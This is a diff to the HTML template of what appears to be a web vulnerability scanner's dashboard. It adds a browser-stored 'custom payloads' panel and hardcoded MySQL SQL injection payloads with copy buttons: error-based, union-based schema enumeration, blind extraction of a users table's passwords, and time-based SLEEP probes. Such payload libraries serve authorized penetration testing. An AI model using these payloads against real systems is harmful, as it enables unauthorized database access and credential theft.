@@ -263,6 +263,20 @@
             <div class="tab-content hidden" id="payload-library">
                 <div class="space-y-6">
                     <h3 class="text-xl font-bold text-gray-900 dark:text-white">📖 SQL Injection Payload Library</h3>
+    <!-- MY CUSTOM PAYLOADS: paste your own -->
+    <div style="margin:16px 0;padding:16px;border:2px solid #000;border-radius:12px;background:#fef9c3;">
+      <h4 style="margin:0 0 8px;font-weight:800;">✏️ My Custom Payloads — Paste Your Own</h4>
+      <p style="margin:0 0 8px;font-size:13px;">Paste 1 payload, or many — one per line. Saved in your browser, survives reload.</p>
+      <textarea id="custom-payload-input" rows="4" placeholder="Paste payload(s) here, one per line...&#10;' OR '1'='1&#10;' AND SLEEP(5)--" style="width:100%;box-sizing:border-box;padding:12px;border:2px solid #000;border-radius:10px;font-family:monospace;font-size:13px;"></textarea>
+      <div style="display:flex;gap:10px;margin-top:10px;flex-wrap:wrap;">
+        <select id="custom-payload-cat" style="padding:10px;border:2px solid #000;border-radius:10px;"><option>Custom</option><option>Error-Based</option><option>Boolean-Based</option><option>Union-Based</option><option>Time-Based</option><option>OOB</option></select>
+        <button type="button" onclick="addCustomPayloads()" style="padding:10px 18px;background:#000;color:#fff;border:2px solid #000;border-radius:10px;font-weight:800;cursor:pointer;">+ Add Payload(s)</button>
+        <button type="button" onclick="clearCustomPayloads()" style="padding:10px 14px;background:#fff;border:2px solid #000;border-radius:10px;font-weight:700;cursor:pointer;">Clear All</button>
+        <span id="custom-payload-msg" style="font-size:13px;align-self:center;"></span>
+      </div>
+      <div id="custom-payload-list" style="margin-top:12px;display:flex;flex-direction:column;gap:8px;"></div>
+    </div>
+
                     
                     <!-- Search Box -->
                     <div class="space-y-2">
@@ -1043,7 +1057,18 @@
                 </div>
             </div>
 
-            <div class="tab-content hidden" id="recent-findings">
+            
+    <!-- ADVANCED: Error-Based (EXTRACTVALUE / UPDATEXML / GROUP BY) -->
+    <div class="border border-gray-200 rounded-lg overflow-hidden" style="margin-top:16px;">
+      <h4 style="padding:12px 16px;background:#f9fafb;font-weight:700;">🔥 Advanced Error-Based</h4>
+      <div class="p-4 space-y-2" id="adv-error"></div>
+    </div>
+    <!-- ADVANCED: Union + Blind + Time -->
+    <div class="border border-gray-200 rounded-lg overflow-hidden" style="margin-top:16px;">
+      <h4 style="padding:12px 16px;background:#f9fafb;font-weight:700;">🎯 Advanced Union / Blind / Time</h4>
+      <div class="p-4 space-y-2" id="adv-union-blind"></div>
+    </div>
+<div class="tab-content hidden" id="recent-findings">
                 <div class="space-y-4">
                     <h5 class="text-lg font-semibold text-gray-900 dark:text-white">🐛 Recent Vulnerability Findings</h5>
                     {% if recent_results %}
@@ -2000,3 +2025,47 @@ async function launchNewScan(){
 </div>
 
 {% endblock %}
+
+<script>
+const ADV_PAYLOADS = {
+  'adv-error': ["' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--", "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT @@version)),1)--", "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT @@version),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)a)--", "' AND JSON_KEYS((SELECT CONVERT((SELECT CONCAT(@@version)) USING utf8)))--"],
+  'adv-union-blind': ["' UNION SELECT 1,@@version,3--", "' UNION SELECT NULL,table_name,NULL FROM INFORMATION_SCHEMA.TABLES--", "' UNION SELECT NULL,column_name,NULL FROM INFORMATION_SCHEMA.COLUMNS WHERE table_name='users'--", "' AND IF(SUBSTRING(@@version,1,1)='5',SLEEP(5),0)--", "' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>100--", "' OR IF(1=1,SLEEP(5),0)--"]
+};
+function payloadRowHTML(pl, badge){
+  const esc = pl.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+  const js = pl.replace(/\\/g,'\\\\').replace(/'/g,"\\'");
+  return '<div class="flex items-center justify-between p-3 bg-gray-50 rounded-lg"><code class="flex-1 text-sm font-mono">'+esc+'</code><span class="badge badge-danger text-xs" style="margin:0 8px;">'+badge+'</span><button class="btn btn-sm btn-secondary" onclick="copyToClipboard(\''+js+'\', this)">📋 Copy</button></div>';
+}
+function renderAdv(){
+  for(const id in ADV_PAYLOADS){
+    const el = document.getElementById(id);
+    if(el) el.innerHTML = ADV_PAYLOADS[id].map(pl=>payloadRowHTML(pl,'Advanced')).join('');
+  }
+}
+function getCustom(){ try{ return JSON.parse(localStorage.getItem('megido_custom_payloads')||'[]'); }catch(e){ return []; } }
+function saveCustom(a){ localStorage.setItem('megido_custom_payloads', JSON.stringify(a)); }
+function renderCustom(){
+  const el = document.getElementById('custom-payload-list'); if(!el) return;
+  const list = getCustom(); const cat = document.getElementById('custom-payload-cat')?.value || 'Custom';
+  if(!list.length){ el.innerHTML = '<p style="font-size:13px;color:#666;">No custom payloads yet — paste above and click Add.</p>'; return; }
+  el.innerHTML = list.map((pl,i)=>{
+    const esc = pl.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+    const js = pl.replace(/\\/g,'\\\\').replace(/'/g,"\\'");
+    return '<div style="display:flex;gap:8px;align-items:center;background:#fff;border:1px solid #ddd;border-radius:8px;padding:10px;"><code style="flex:1;font-size:13px;word-break:break-all;">'+esc+'</code><button onclick="copyToClipboard(\''+js+'\', this)" style="padding:6px 10px;border:1px solid #000;border-radius:8px;background:#fff;cursor:pointer;">📋 Copy</button><button onclick="deleteCustomPayload('+i+')" style="padding:6px 10px;border:1px solid #c00;color:#c00;border-radius:8px;background:#fff;cursor:pointer;">🗑️</button></div>';
+  }).join('');
+}
+function addCustomPayloads(){
+  const ta = document.getElementById('custom-payload-input'); const msg = document.getElementById('custom-payload-msg');
+  const lines = ta.value.split(/\n/).map(s=>s.trim()).filter(Boolean);
+  if(!lines.length){ msg.textContent='Paste at least 1 payload.'; return; }
+  const list = getCustom(); let added=0;
+  lines.forEach(pl=>{ if(!list.includes(pl)){ list.push(pl); added++; } });
+  saveCustom(list); ta.value=''; msg.textContent = added+' added. Total: '+list.length;
+  renderCustom();
+}
+function deleteCustomPayload(i){ const l=getCustom(); l.splice(i,1); saveCustom(l); renderCustom(); }
+function clearCustomPayloads(){ if(!confirm('Clear all custom payloads?')) return; saveCustom([]); renderCustom(); }
+document.addEventListener('DOMContentLoaded', ()=>{ renderAdv(); renderCustom(); });
+// Also render if tabs are lazy-loaded
+setTimeout(()=>{ renderAdv(); renderCustom(); }, 500);
+</script>
